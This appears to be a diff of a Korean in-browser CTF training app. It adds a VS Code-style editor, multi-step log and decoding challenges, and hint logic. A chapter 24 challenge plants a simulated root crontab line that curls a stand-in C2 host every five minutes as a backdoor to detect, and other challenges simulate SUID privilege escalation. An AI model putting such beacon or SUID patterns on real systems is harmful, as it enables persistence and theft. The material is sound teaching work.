@@ -201,6 +201,56 @@ html,body{margin:0;height:100%;overflow:hidden;font-family:var(--sans);color:var
 .ide-out .oh input{flex:1;background:#191a1f;border:1px solid #2a2c33;border-radius:6px;color:#d7dbe0;font-family:var(--mono);font-size:11.5px;padding:3px 8px}
 .ide-console{flex:1;overflow:auto;padding:8px 10px;font-family:var(--mono);font-size:12.5px;line-height:1.5;white-space:pre-wrap;color:#d7dbe0}
 .ide-console .e{color:#ff8a72}
+/* VS Code 스타일 코드 에디터 */
+.vsc{display:flex;flex:1;min-height:0;background:#1e1e1e;color:#cccccc}
+.vsc-act{width:48px;flex:none;background:#333333;display:flex;flex-direction:column;align-items:center;padding-top:8px;gap:4px;border-right:1px solid #252526}
+.vsc-act .ab{width:48px;height:44px;display:flex;align-items:center;justify-content:center;color:#858585;cursor:pointer;border-left:2px solid transparent;font-size:19px}
+.vsc-act .ab.on{color:#fff;border-left-color:#007acc}
+.vsc-act .ab:hover{color:#fff}
+.vsc-act .sp{flex:1}
+.vsc-side{width:200px;flex:none;background:#252526;display:flex;flex-direction:column;min-height:0;border-right:1px solid #1b1b1b}
+.vsc-side.hidden{display:none}
+.vsc-side .sh{display:flex;align-items:center;justify-content:space-between;padding:9px 8px 7px 14px;font-size:11px;letter-spacing:.6px;color:#bbbbbb;text-transform:uppercase}
+.vsc-side .sh .acts{display:flex;gap:2px}
+.vsc-side .sh button{background:none;border:none;color:#c5c5c5;cursor:pointer;font-size:15px;width:22px;height:22px;border-radius:5px;line-height:1}
+.vsc-side .sh button:hover{background:#2a2d2e;color:#fff}
+.vsc-files{flex:1;overflow:auto;padding:2px 0 8px}
+.vsc-file{display:flex;align-items:center;gap:7px;padding:3px 8px 3px 16px;font-size:13px;cursor:pointer;color:#cccccc;white-space:nowrap}
+.vsc-file:hover{background:#2a2d2e}
+.vsc-file.on{background:#37373d}
+.vsc-file .dot{width:14px;flex:none;text-align:center;font-weight:800;font-size:11px}
+.vsc-file .nm{flex:1;overflow:hidden;text-overflow:ellipsis}
+.vsc-file .del{opacity:0;color:#999;font-size:14px;width:16px;text-align:center}
+.vsc-file:hover .del{opacity:1}
+.vsc-file .del:hover{color:#fff}
+.vsc-body{flex:1;display:flex;flex-direction:column;min-height:0;min-width:0}
+.vsc-tabs{display:flex;align-items:stretch;background:#252526;min-height:35px;border-bottom:1px solid #1b1b1b;overflow-x:auto}
+.vsc-tab{display:flex;align-items:center;gap:7px;padding:0 10px 0 13px;font-size:12.5px;color:#969696;background:#2d2d2d;border-right:1px solid #1b1b1b;cursor:pointer;white-space:nowrap;font-family:var(--mono)}
+.vsc-tab.on{background:#1e1e1e;color:#fff}
+.vsc-tab.on::after{content:"";position:absolute}
+.vsc-tab .dot{font-weight:800;font-size:11px}
+.vsc-tab .x{opacity:.5;font-size:14px;width:16px;text-align:center;border-radius:4px}
+.vsc-tab .x:hover{opacity:1;background:#ffffff22}
+.vsc-tab.on .x{opacity:.8}
+.vsc-run{margin-left:auto;display:flex;align-items:center;gap:6px;padding:0 10px;flex:none}
+.vsc-run button{font-size:12px;font-weight:700;border:none;border-radius:5px;padding:5px 12px;cursor:pointer;color:#fff;display:flex;align-items:center;gap:5px}
+.vsc-run .run{background:#2e9e4f}.vsc-run .run:hover{background:#37b85c}
+.vsc-run .dbg{background:#c07b1e}.vsc-run .dbg:hover{background:#d88c28}
+.vsc-status{height:22px;flex:none;background:#007acc;color:#fff;display:flex;align-items:center;font-size:11.5px;font-family:var(--mono)}
+.vsc-status .l{flex:1;display:flex;align-items:center;gap:0}
+.vsc-status .seg{padding:0 9px;height:22px;display:flex;align-items:center;gap:5px;cursor:default}
+.vsc-status .seg.btn{cursor:pointer}.vsc-status .seg.btn:hover{background:#1f8ad2}
+.vsc-empty{flex:1;display:flex;flex-direction:column;align-items:center;justify-content:center;color:#6a6a6a;gap:10px;font-size:13px}
+.vsc-empty .big{font-size:15px;color:#888}
+.vsc-empty button{background:#0e639c;border:none;color:#fff;padding:7px 16px;border-radius:6px;cursor:pointer;font-size:13px}
+.vsc-empty button:hover{background:#1177bb}
+/* 언어 선택 팝업 */
+.langpick{position:absolute;z-index:50;background:#252526;border:1px solid #454545;border-radius:7px;box-shadow:0 8px 30px rgba(0,0,0,.5);padding:5px;min-width:200px;max-height:260px;overflow:auto}
+.langpick .hdr{font-size:11px;color:#9aa0a8;padding:5px 9px 7px}
+.langpick .li{display:flex;align-items:center;gap:9px;padding:7px 9px;border-radius:5px;cursor:pointer;font-size:13px;color:#ddd}
+.langpick .li:hover{background:#094771}
+.langpick .li .dot{font-weight:800;width:14px;text-align:center}
+.langpick .li .ex{margin-left:auto;color:#777;font-size:11px}
 .hl{background:rgba(224,181,106,.18);outline:1px solid rgba(224,181,106,.4)}
 .tb-btn{background:#20242e;border:1px solid #313743;color:#cfd4dd;font-size:11px;border-radius:7px;padding:4px 10px;cursor:pointer;margin-left:6px}
 .tb-btn:hover{background:#2a3040}
@@ -526,7 +576,7 @@ function writeToFile(p,data,append,euid){const parts=resolvePath(p),par=parentOf
 /* ============================================================
    CTF 커리큘럼
    ============================================================ */
-const CH={1:'기초 · 1. 리눅스 기초',2:'기초 · 2. 파일과 권한',3:'기초 · 3. 인코딩·암호',4:'기초 · 4. 셸·파이프라인',5:'침투 · 5. 권한 상승',6:'분석 · 6. 네트워크',7:'침투 · 7. 웹 보안',8:'분석 · 8. 포너블·포렌식 입문',9:'침투 · 9. 실전 네트워크(도구)',10:'침투 · 10. 실전 웹(도구)',11:'침투 · 11. 실전 Pwn(도구)',12:'분석 · 12. 로그 분석',13:'분석 · 13. 데이터·포렌식',14:'침투 · 14. 웹 침투 심화',15:'침투 · 15. 정찰·열거',16:'침투 · 16. 권한 상승 심화',20:'기초 · 20. 파일·검색 연습',21:'기초 · 21. 디코딩 연습',22:'분석 · 22. 로그·포렌식 연습',23:'침투 · 23. 웹 연습',24:'침투 · 24. 정찰·권한 연습'};
+const CH={1:'기초 · 1. 리눅스 기초',2:'기초 · 2. 파일과 권한',3:'기초 · 3. 인코딩·암호',4:'기초 · 4. 셸·파이프라인',5:'침투 · 5. 권한 상승',6:'분석 · 6. 네트워크',7:'침투 · 7. 웹 보안',8:'분석 · 8. 포너블·포렌식 입문',17:'종합 · 17. 복합 실전 (멀티스텝)',9:'침투 · 9. 실전 네트워크(도구)',10:'침투 · 10. 실전 웹(도구)',11:'침투 · 11. 실전 Pwn(도구)',12:'분석 · 12. 로그 분석',13:'분석 · 13. 데이터·포렌식',14:'침투 · 14. 웹 침투 심화',15:'침투 · 15. 정찰·열거',16:'침투 · 16. 권한 상승 심화',20:'기초 · 20. 파일·검색 연습',21:'기초 · 21. 디코딩 연습',22:'분석 · 22. 로그·포렌식 연습',23:'침투 · 23. 웹 연습',24:'침투 · 24. 정찰·권한 연습'};
 function suidReader(path,flag){return prog((args,ctx)=>{const n=getByPath(path);if(n&&canRead(n,ctx.euid))return{out:'[권한 상승 성공]\n'+n.data.trim(),code:0,cls:'flag'};return{out:'권한이 부족합니다.',code:1,cls:'err'};},'root','4755');}
 
 const CHALLENGES=[
@@ -998,6 +1048,45 @@ const CHALLENGES=[
     add({ch:24,ref,title:'지속성 크론 #'+i,desc:'예약 작업을 확인해 주기적으로 외부에 접속하는 백도어를 찾으세요.',stages:['crontab 확인'],flag:fl,solve:'cat /etc/crontab',explain:'공격자가 심은 주기적 외부 접속(beacon)은 재부팅 후에도 살아남는 지속성 기법입니다.',setup(){FS.c.etc.c['crontab']=file('# m h dom mon dow user command\n0 3 * * * root /opt/backup.sh\n*/5 * * * * root curl http://c2.evil/b?id='+fl+'\n','root');}});}
   ['logview','auditor','reporter','monitor','collector2'].forEach((nm,i)=>{const ref='24-'+(17+i),fl=fid(ref);
     add({ch:24,ref,title:'SUID 악용 ('+nm+')',desc:nm+' 은 root 권한으로 파일을 읽어 주는 SUID 프로그램입니다. 악용해 root 전용 비밀을 읽으세요.',stages:['s 비트 확인','프로그램 실행'],flag:fl,nudge:'SUID(s 비트) 프로그램은 소유자(root) 권한으로 실행됩니다. ls -l 로 확인한 뒤 실행하세요.',solve:'./'+nm,explain:'SUID(4755) 프로그램은 소유자 권한으로 돕니다. root 전용 파일을 읽어 주는 SUID 는 권한 상승 통로입니다.',setup(){getByPath('/root').c['s'+i+'.txt']=file(fl+'\n','root','0600');home().c[nm]=suidReader('/root/s'+i+'.txt',fl);}});});
+
+  /* ---- CH17 복합 실전 (멀티스텝: 여러 기법을 연결해야 풀림) ---- */
+  const mk17=(ref,o)=>add(Object.assign({ch:17,ref},o));
+  {const fl=fid('17-1'),tok=b64(fl);
+   mk17('17-1',{title:'세션 토큰 탈취',desc:'수천 줄의 접속 로그 app.log 안에 세션 토큰이 한 줄 섞여 있습니다. 토큰 줄을 찾아 값만 뽑고, 인코딩을 풀어 플래그를 얻으세요. (검색 → 추출 → 디코드)',
+    stages:['토큰이 든 줄 검색','값만 잘라내기','인코딩 해제'],flag:fl,
+    solve:'grep token= app.log | cut -d= -f2 | base64 -d',
+    explain:'방대한 로그에서 grep 으로 단서를 찾고, cut 으로 값만 분리한 뒤, base64 로 디코드하는 전형적인 연쇄 분석입니다. 한 명령이 아니라 파이프로 기법을 잇는 것이 핵심입니다.',
+    setup(){home().c['app.log']=file(bigLog('access','token='+tok,700),'tester');}});}
+  {const fl=fid('17-2');
+   mk17('17-2',{title:'이중 인코딩 복호',desc:'payload.enc 는 두 겹으로 감싸여 있습니다 — 먼저 Base64, 그 안은 글자가 13칸 밀려(ROT13) 있습니다. 바깥부터 차례로 벗겨 내세요.',
+    stages:['Base64 해제','ROT13 되돌리기'],flag:fl,
+    solve:'cat payload.enc | base64 -d | tr A-Za-z N-ZA-Mn-za-m',
+    explain:'인코딩이 여러 겹일 때는 바깥부터 벗깁니다. Base64 로 한 겹, tr 로 ROT13 한 겹을 되돌립니다. "암호 같지만 사실 인코딩"의 전형입니다.',
+    setup(){home().c['payload.enc']=file(b64(rot(fl))+'\n','tester');}});}
+  {const fl=fid('17-3'),key=b64(fl);
+   mk17('17-3',{title:'바이너리 키 추출',desc:'core.bin 바이너리 안에 KEY: 로 시작하는 문자열이 숨어 있습니다. 읽을 수 있는 문자열만 뽑아 그 키를 찾고 디코드하세요. (strings → 검색 → 추출 → 디코드)',
+    stages:['문자열 추출','KEY 줄 검색','값 분리','디코드'],flag:fl,
+    solve:'strings core.bin | grep KEY | cut -d: -f2 | base64 -d',
+    explain:'바이너리는 strings 로 읽을 수 있는 조각만 뽑아 분석합니다. 하드코딩된 키·비밀은 이렇게 drops 됩니다.',
+    setup(){home().c['core.bin']=file('\x7fELF\x01\x01\x00rubbish\x00\x02KEY:'+key+'\x00\x00moredata\x01\x02','tester');}});}
+  {const fl=fid('17-4'),note=b64(fl);
+   mk17('17-4',{title:'DB 덤프 피벗',desc:'유출된 users.csv 에서 admin 계정 행의 note 열(3번째)에 Base64 로 비밀이 들어 있습니다. 해당 행을 찾아 열을 잘라 디코드하세요.',
+    stages:['admin 행 검색','3번째 열 추출','디코드'],flag:fl,
+    solve:'grep admin users.csv | cut -d, -f3 | base64 -d',
+    explain:'구조화된 데이터(CSV)는 grep 으로 행을, cut 으로 열을 뽑아 정확히 원하는 값에 도달합니다.',
+    setup(){home().c['users.csv']=file('user,role,note\nalice,user,'+b64('not here')+'\nadmin,admin,'+note+'\nbob,user,'+b64('nope')+'\n','tester');}});}
+  {const fl=fid('17-5');
+   mk17('17-5',{title:'로그 상관분석',desc:'auth.log 는 대부분 로그인 실패(Failed)지만, 단 한 줄의 성공(Accepted) 기록에 플래그가 남아 있습니다. 성공 줄만 걸러 플래그 패턴만 추출하세요.',
+    stages:['Accepted 줄만 남기기','플래그 패턴만 추출'],flag:fl,
+    solve:'grep Accepted auth.log | grep -o "HACK{[^}]*}"',
+    explain:'공격 흔적은 수많은 정상·실패 기록 속 "다른 한 줄"에 있습니다. grep 으로 좁히고 grep -o 로 원하는 패턴만 정확히 뽑습니다.',
+    setup(){let L=[];for(let k=0;k<400;k++)L.push('May 3 10:'+(k%60)+' sshd: Failed password for root from 10.0.0.'+(k%255));L.splice(231,0,'May 3 10:31 sshd: Accepted password for admin note='+fl);home().c['auth.log']=file(L.join('\n')+'\n','tester');}});}
+  {const fl=fid('17-6'),revd=fl.split('').reverse().join('');
+   mk17('17-6',{title:'뒤집힌 기록',desc:'dump.txt 의 어느 한 줄이 통째로 뒤집혀 저장돼 있습니다. 모든 줄을 되뒤집은 뒤 플래그가 든 줄만 찾으세요.',
+    stages:['줄 뒤집기','플래그 줄 검색'],flag:fl,
+    solve:'cat dump.txt | rev | grep HACK',
+    explain:'rev 는 각 줄을 좌우로 뒤집습니다. 뒤집힌 데이터를 되돌린 뒤 grep 으로 찾는 2단 조합입니다.',
+    setup(){home().c['dump.txt']=file(['normal line one','gol metsys','noise data here',revd,'another entry','tail log'].join('\n')+'\n','tester');}});}
 })();
 
 /* ---- 힌트는 정답을 직접 주지 않는 '넛지'로, 정확한 풀이 명령은 solve 에 보관(해결 후 공개) ---- */
@@ -1035,8 +1124,29 @@ function makeNudge(ch){
   if(/writefile[^;]*app\.conf/.test(s))t.push('SUID 프로그램이 읽는 설정 파일을 당신이 쓸 수 있는지 확인하고 경로를 바꿔 보세요.');
   if(/\.\/[A-Za-z]/.test(s)&&!t.length)t.push('SUID(s 비트) 프로그램은 소유자 권한으로 실행됩니다 — ls -l 로 확인 후 실행하세요.');
   if(!t.length)t.push('문제 설명과 진행 단계를 다시 읽고, 어떤 명령이 이 상황에 맞을지 떠올려 보세요.');
-  return t.join(' ');
+  /* 기초 트랙은 구체적 방법을 안내, 상위 트랙(분석/침투)은 '배운 걸 적용'하도록 개념만 */
+  const BASICS=new Set([1,2,3,4,20,21]);
+  if(BASICS.has(ch.ch))return t.join(' ');
+  return nudgeHigh(ch.ch);
 }
+function nudgeHigh(chn){const M={
+ 5:'권한 상승 문제입니다. 공부 노트 "권한 상승"의 점검 순서(id · sudo -l · SUID · PATH)를 직접 적용하세요. 정답 명령은 알려주지 않습니다.',
+ 6:'네트워크 정찰 문제입니다. 열린 포트를 찾고 그 서비스에 직접 접속해 단서를 얻으세요(공부 노트 "네트워크 기초").',
+ 7:'웹 취약점 문제입니다. 입력이 어디로 흘러가는지(DB·HTML·파일·셸)를 먼저 판단하고 공부 노트 "웹 취약점"의 예제를 골라 적용하세요.',
+ 8:'주어진 바이너리/덤프를 분석하는 문제입니다. file·strings·xxd 로 실제 내용을 들여다보세요(공부 노트 "리버싱·포너블", "파일 시그니처").',
+ 9:'실전 네트워크 문제입니다. Tool의 정찰 도구로 표면을 파악한 뒤 터미널로 파고드세요.',
+ 10:'실전 웹 문제입니다. Tool의 웹 도구로 약점을 찾고 curl 로 검증하세요.',
+ 11:'실전 Pwn 문제입니다. 보호기법을 먼저 확인하고 버퍼 경계를 넘기는 입력을 구성하세요(공부 노트 "컴퓨터 구조").',
+ 12:'로그 분석 문제입니다. 정상과 다른 한 줄을 찾는 것이 핵심입니다. 공부 노트 "포렌식·로그 분석"의 필터 기법을 적용하세요.',
+ 13:'데이터·포렌식 문제입니다. 위장·숨김을 의심하고 바이트 단위로 확인하세요(공부 노트 "스테가노그래피", "파일 시그니처").',
+ 14:'웹 침투 심화 문제입니다. 기본 취약점을 조합하거나 한 단계 우회가 필요합니다(공부 노트 "웹 취약점 심화").',
+ 15:'정찰·열거 문제입니다. 공부 노트 "정찰·열거"의 체크리스트를 위에서부터 훑으세요.',
+ 16:'권한 상승 심화 문제입니다. 여러 경로(SUID·sudo·PATH·설정·주입) 중 어느 것이 열려 있는지 열거로 찾으세요.',
+ 17:'종합 문제입니다. 한 기법으로는 풀리지 않습니다 — 정찰로 얻은 단서를 다음 단계의 입력으로 이어서, 배운 기법을 연결해 적용하세요.',
+ 22:'로그·포렌식 연습입니다. 배운 grep·cut·sort·uniq 조합으로 비정상 데이터를 추려 내세요.',
+ 23:'웹 연습입니다. payload가 어디로 흘러가는지 생각하고 직접 요청을 만들어 보세요.',
+ 24:'정찰·권한 연습입니다. 열거 명령으로 수상한 흔적(계정·권한·설정)을 찾으세요.'};
+ return M[chn]||'지금까지 배운 기법을 떠올려 이 상황에 맞는 것을 직접 골라 적용하세요. 정답 명령은 알려주지 않습니다.';}
 /* 원본 문제들의 정확한 풀이 명령(solve) 보정 + 넛지 */
 const SOLVE_FIX={
  '1-2':{solve:'cat vault/inner/flag.txt'},
@@ -1552,9 +1662,10 @@ SELECT * FROM users WHERE role = 'administrator';
 `};
 let pyLoading=null,cLoading=null,sqlLoading=null;
 function loadScriptOnce(url){return new Promise((res,rej)=>{const s=document.createElement('script');s.src=url;s.onload=res;s.onerror=()=>rej(new Error('로드 실패: '+url));document.head.appendChild(s);});}
-function ensureSkulpt(){if(pyLoading)return pyLoading;pyLoading=loadScriptOnce('https://cdnjs.cloudflare.com/ajax/libs/skulpt/1.2.0/skulpt.min.js').then(()=>loadScriptOnce('https://cdnjs.cloudflare.com/ajax/libs/skulpt/1.2.0/skulpt-stdlib.js'));return pyLoading;}
-function ensureJSCPP(){if(cLoading)return cLoading;cLoading=loadScriptOnce('https://unpkg.com/jscpp@2.0.4/dist/JSCPP.es5.min.js');return cLoading;}
-function ensureAlasql(){if(sqlLoading)return sqlLoading;sqlLoading=loadScriptOnce('https://cdnjs.cloudflare.com/ajax/libs/alasql/3.1.0/alasql.min.js');return sqlLoading;}
+/* 엔진은 아티팩트에 동봉되어 같은 출처에서 로드됩니다(런타임에 외부 CDN 불필요). */
+function ensureSkulpt(){if(pyLoading)return pyLoading;pyLoading=loadScriptOnce('skulpt.min.js').then(()=>loadScriptOnce('skulpt-stdlib.js'));return pyLoading;}
+function ensureJSCPP(){if(cLoading)return cLoading;cLoading=loadScriptOnce('JSCPP.es5.min.js');return cLoading;}
+function ensureAlasql(){if(sqlLoading)return sqlLoading;sqlLoading=loadScriptOnce('alasql.min.js');return sqlLoading;}
 
 const HLLANGS=(()=>{const S=a=>new Set(a);
  const CTRL=['if','else','elif','for','while','do','return','break','continue','switch','case','try','except','catch','finally','raise','throw','yield','await','with','then','fi','done','esac','in','pass'];
@@ -1566,7 +1677,8 @@ const HLLANGS=(()=>{const S=a=>new Set(a);
   sql:{line:'--',block:true,caseless:true,ctrl:S(['and','or','not','in','where','having','case','when','then','else','end','join','left','right','inner','outer','on','union']),kw:S(['select','from','insert','into','values','update','set','delete','create','table','drop','alter','order','by','group','limit','offset','as','distinct','count','sum','avg','min','max','like','null','primary','key','foreign','references','default','index','view']),types:S([])}
  };})();
 function hlTokenize(code,lang){
- const cfg=HLLANGS[lang]||HLLANGS.js;const n=code.length;let i=0,out='';
+ const cfg=HLLANGS[lang];if(!cfg)return code.replace(/[&<>]/g,c=>c==='&'?'&amp;':c==='<'?'&lt;':'&gt;');
+ const n=code.length;let i=0,out='';
  const escS=s=>s.replace(/[&<>]/g,c=>c==='&'?'&amp;':c==='<'?'&lt;':'&gt;');
  const span=(cls,s)=>'<span class="tk-'+cls+'">'+escS(s)+'</span>';
  while(i<n){const c=code[i],rest=code.slice(i);
@@ -1583,49 +1695,96 @@ function hlTokenize(code,lang){
   out+=escS(c);i++;}
  return out;
 }
-function openCode(){const w=makeWindow('code','코드 편집기','code',{w:880,h:580,onReady:(body)=>{
-  const files=JSON.parse(JSON.stringify(CODE_DEFAULT));let cur='main.py';const breakpoints={'main.py':new Set(),'main.c':new Set(),'main.js':new Set(),'script.sh':new Set(),'query.sql':new Set()};
+function openCode(){const w=makeWindow('code','코드 에디터','code',{w:920,h:620,onReady:(body)=>{
+  const LANGS={
+   py:{name:'Python',hl:'py',ic:'PY',col:'#4B8BBE'},
+   c:{name:'C',hl:'c',ic:'C',col:'#6aa0e0'},
+   js:{name:'JavaScript',hl:'js',ic:'JS',col:'#e6c84a'},
+   sh:{name:'Shell Script',hl:'sh',ic:'SH',col:'#89e051'},
+   sql:{name:'SQL',hl:'sql',ic:'DB',col:'#e38c00'},
+   html:{name:'HTML',hl:'',ic:'<>',col:'#e06a3b'},
+   txt:{name:'Plain Text',hl:'',ic:'≡',col:'#9aa0a8'}};
+  const RUNNABLE={py:1,c:1,js:1,sh:1,sql:1};
+  const TEMPLATES={py:'# Python\nprint("Hello, hackpra!")\n',
+   c:'#include <stdio.h>\nint main(){\n    printf("Hello, hackpra!\\n");\n    return 0;\n}\n',
+   js:'// JavaScript\nconsole.log("Hello, hackpra!");\n',
+   sh:'#!/bin/bash\necho "Hello, hackpra!"\n',
+   sql:"-- SQL\nCREATE TABLE t(id INT, name STRING);\nINSERT INTO t VALUES (1,'admin');\nSELECT * FROM t;\n",
+   html:'<!doctype html>\n<h1>Hello</h1>\n',txt:''};
+  const extOf=n=>{const i=n.lastIndexOf('.');return i<0?'':n.slice(i+1).toLowerCase();};
+  const langKey=n=>{const e=extOf(n);return LANGS[e]?e:'txt';};
+  let FILES=Object.keys(CODE_DEFAULT).map(n=>({n,c:CODE_DEFAULT[n]}));
+  let openTabs=FILES.map(f=>f.n);let cur='main.py';
+  const bp={};FILES.forEach(f=>bp[f.n]=new Set());
+  const fileByName=n=>FILES.find(f=>f.n===n);
   const ide=document.createElement('div');ide.className='ide';
   ide.innerHTML=
-   '<div class="ide-top">'
-   +'<div class="tab active" data-f="main.py">main.py</div><div class="tab" data-f="main.c">main.c</div><div class="tab" data-f="main.js">main.js</div><div class="tab" data-f="script.sh">script.sh</div><div class="tab" data-f="query.sql">query.sql</div>'
-   +'<span class="sp"></span>'
-   +'<button class="run">▶ 실행</button><button class="dbg">디버그</button>'
-   +'</div>'
-   +'<div class="ide-mid"><div class="ide-edit"><div class="ide-gutter"></div><div class="ide-wrap"><pre class="ide-hl" aria-hidden="true"><code></code></pre><textarea class="ide-ta" spellcheck="false"></textarea></div></div>'
-   +'<div class="ide-dbg"><div class="dh">디버거 · 변수 검사<button class="dstop" style="margin-left:auto">■ 닫기</button></div><div class="ide-vars"></div></div></div>'
-   +'<div class="ide-out"><div class="oh">출력 <span class="st"></span> · stdin: <input class="stdin" placeholder="프로그램 입력(옵션)"></div><div class="ide-console"></div></div>';
+   '<div class="vsc">'
+   +'<div class="vsc-act"><div class="ab on" title="탐색기"><svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linejoin="round"><path d="M4 3h8l5 5v13H4z"/><path d="M12 3v6h5"/></svg></div><div class="sp"></div></div>'
+   +'<div class="vsc-side"><div class="sh"><span>탐색기</span><div class="acts"><button class="nf" title="새 파일">＋</button></div></div><div class="vsc-files"></div></div>'
+   +'<div class="vsc-body">'
+   +'<div class="vsc-tabs"></div>'
+   +'<div class="ide-mid" style="flex:1"><div class="ide-edit"><div class="ide-gutter"></div><div class="ide-wrap"><pre class="ide-hl" aria-hidden="true"><code></code></pre><textarea class="ide-ta" spellcheck="false"></textarea></div></div>'
+   +'<div class="ide-dbg"><div class="dh">디버거 · 변수<button class="dstop" style="margin-left:auto">■ 닫기</button></div><div class="ide-vars"></div></div></div>'
+   +'<div class="ide-out"><div class="oh">출력 <span class="st"></span> · stdin: <input class="stdin" placeholder="프로그램 입력(옵션)"></div><div class="ide-console"></div></div>'
+   +'<div class="vsc-empty" style="display:none"><div class="big">열린 파일이 없습니다</div><button class="nf2">＋ 새 파일 만들기</button></div>'
+   +'</div></div>'
+   +'<div class="vsc-status"><div class="l"></div><div class="seg lang btn"></div><div class="seg pos">Ln 1, Col 1</div><div class="seg">Spaces: 4</div><div class="seg">UTF-8</div></div>';
   body.appendChild(ide);
-  const ta=ide.querySelector('.ide-ta'),gutter=ide.querySelector('.ide-gutter'),cons=ide.querySelector('.ide-console'),st=ide.querySelector('.st'),
+  const tabsEl=ide.querySelector('.vsc-tabs'),filesEl=ide.querySelector('.vsc-files'),emptyEl=ide.querySelector('.vsc-empty'),
+        midEl=ide.querySelector('.ide-mid'),outEl=ide.querySelector('.ide-out'),
+        ta=ide.querySelector('.ide-ta'),gutter=ide.querySelector('.ide-gutter'),cons=ide.querySelector('.ide-console'),st=ide.querySelector('.st'),
         hl=ide.querySelector('.ide-hl'),hlCode=hl.querySelector('code'),
-        dbgPanel=ide.querySelector('.ide-dbg'),varsEl=ide.querySelector('.ide-vars'),stdinEl=ide.querySelector('.stdin');
-  ta.value=files[cur];
-  function langOf(){return cur.split('.').pop();}
+        dbgPanel=ide.querySelector('.ide-dbg'),varsEl=ide.querySelector('.ide-vars'),stdinEl=ide.querySelector('.stdin'),
+        langSeg=ide.querySelector('.seg.lang'),posSeg=ide.querySelector('.seg.pos');
+  function hlOf(){return LANGS[langKey(cur)].hl;}
   function syncScroll(){hl.scrollTop=ta.scrollTop;hl.scrollLeft=ta.scrollLeft;gutter.scrollTop=ta.scrollTop;}
-  function highlight(){hlCode.innerHTML=hlTokenize(ta.value,langOf());syncScroll();}
-  function updGutter(){const n=ta.value.split('\n').length;let s='';const bp=breakpoints[cur];for(let i=1;i<=n;i++)s+=(bp.has(i)?'<span class="bp">●'+i+'</span>':i)+'\n';gutter.innerHTML=s;gutter.scrollTop=ta.scrollTop;}
-  ta.addEventListener('input',()=>{files[cur]=ta.value;updGutter();highlight();});
-  ta.addEventListener('scroll',syncScroll);
-  ta.addEventListener('keydown',e=>{if(e.key==='Tab'){e.preventDefault();const s=ta.selectionStart;ta.value=ta.value.slice(0,s)+'    '+ta.value.slice(ta.selectionEnd);ta.selectionStart=ta.selectionEnd=s+4;files[cur]=ta.value;updGutter();highlight();}});
-  gutter.addEventListener('click',e=>{const r=gutter.getBoundingClientRect();const y=e.clientY-r.top+gutter.scrollTop;const line=Math.floor(y/ (13*1.5))+1;const bp=breakpoints[cur];if(bp.has(line))bp.delete(line);else bp.add(line);updGutter();});
-  ide.querySelectorAll('.tab').forEach(t=>t.onclick=()=>{cur=t.dataset.f;ide.querySelectorAll('.tab').forEach(x=>x.classList.toggle('active',x===t));ta.value=files[cur];updGutter();highlight();clearHL();});
+  function highlight(){hlCode.innerHTML=hlTokenize(ta.value,hlOf());syncScroll();}
+  function updGutter(){const n=ta.value.split('\n').length;let s='';const b=bp[cur]||new Set();for(let i=1;i<=n;i++)s+=(b.has(i)?'<span class="bp">●'+i+'</span>':i)+'\n';gutter.innerHTML=s;gutter.scrollTop=ta.scrollTop;}
+  function updPos(){const p=ta.value.slice(0,ta.selectionStart);const ln=p.split('\n').length;const col=p.length-p.lastIndexOf('\n');posSeg.textContent='Ln '+ln+', Col '+col;}
   function w2(s,cls){const d=document.createElement('div');if(cls)d.className=cls;d.textContent=s;cons.appendChild(d);cons.scrollTop=cons.scrollHeight;}
   function clearCons(){cons.innerHTML='';}
-  function clearHL(){/* 변수 패널 중심 디버깅 */}
-  updGutter();highlight();
-
-  /* ----- 실행 ----- */
-  ide.querySelector('.run').onclick=async()=>{clearCons();dbgPanel.style.display='none';st.textContent='실행 중...';
-    const e=cur.split('.').pop();
-    if(e==='py')await runPython(files[cur],false);
-    else if(e==='c')await runC(files[cur]);
-    else if(e==='js')await runJS(files[cur]);
-    else if(e==='sh')await runBash(files[cur]);
-    else if(e==='sql')await runSQL(files[cur]);};
-  ide.querySelector('.dbg').onclick=async()=>{clearCons();st.textContent='디버그 준비...';
-    if(cur.endsWith('.py')){dbgPanel.style.display='flex';await runPython(files[cur],true);}
-    else{dbgPanel.style.display='none';w2('ⓘ 스텝/변수 디버깅은 Python 전용입니다. 다른 언어는 ▶ 실행으로 확인하세요.','');ide.querySelector('.run').click();}};
+  function showEditor(on){midEl.style.display=on?'flex':'none';outEl.style.display=on?'flex':'none';emptyEl.style.display=on?'none':'flex';}
+  function renderFiles(){filesEl.innerHTML='';FILES.forEach(f=>{const L=LANGS[langKey(f.n)];const el=document.createElement('div');el.className='vsc-file'+(f.n===cur?' on':'');
+    el.innerHTML='<span class="dot" style="color:'+L.col+'">'+L.ic+'</span><span class="nm">'+esc(f.n)+'</span><span class="del" title="삭제">×</span>';
+    el.querySelector('.nm').onclick=()=>openFile(f.n);el.querySelector('.dot').onclick=()=>openFile(f.n);
+    el.querySelector('.del').onclick=(ev)=>{ev.stopPropagation();deleteFile(f.n);};filesEl.appendChild(el);});}
+  function renderTabs(){tabsEl.innerHTML='';openTabs.forEach(n=>{const L=LANGS[langKey(n)];const t=document.createElement('div');t.className='vsc-tab'+(n===cur?' on':'');
+    t.innerHTML='<span class="dot" style="color:'+L.col+'">'+L.ic+'</span><span class="nm">'+esc(n)+'</span><span class="x">×</span>';
+    t.querySelector('.nm').onclick=()=>openFile(n);t.querySelector('.dot').onclick=()=>openFile(n);
+    t.querySelector('.x').onclick=(ev)=>{ev.stopPropagation();closeTab(n);};tabsEl.appendChild(t);});
+    const run=document.createElement('div');run.className='vsc-run';run.innerHTML='<button class="run">▶ 실행</button><button class="dbg">디버그</button>';
+    if(!openTabs.length)run.style.display='none';tabsEl.appendChild(run);
+    run.querySelector('.run').onclick=doRun;run.querySelector('.dbg').onclick=doDebug;}
+  function loadEditor(){const f=fileByName(cur);if(!f){showEditor(false);langSeg.textContent='';return;}showEditor(true);ta.value=f.c;updGutter();highlight();updPos();langSeg.textContent=LANGS[langKey(cur)].name;}
+  function render(){renderFiles();renderTabs();loadEditor();}
+  function openFile(n){if(!fileByName(n))return;if(!openTabs.includes(n))openTabs.push(n);cur=n;clearCons();dbgPanel.style.display='none';render();ta.focus();}
+  function closeTab(n){const i=openTabs.indexOf(n);if(i<0)return;openTabs.splice(i,1);if(cur===n)cur=openTabs[Math.max(0,i-1)]||openTabs[0]||null;render();}
+  function deleteFile(n){const i=FILES.findIndex(f=>f.n===n);if(i<0)return;FILES.splice(i,1);delete bp[n];const j=openTabs.indexOf(n);if(j>=0)openTabs.splice(j,1);if(cur===n)cur=openTabs[0]||null;render();}
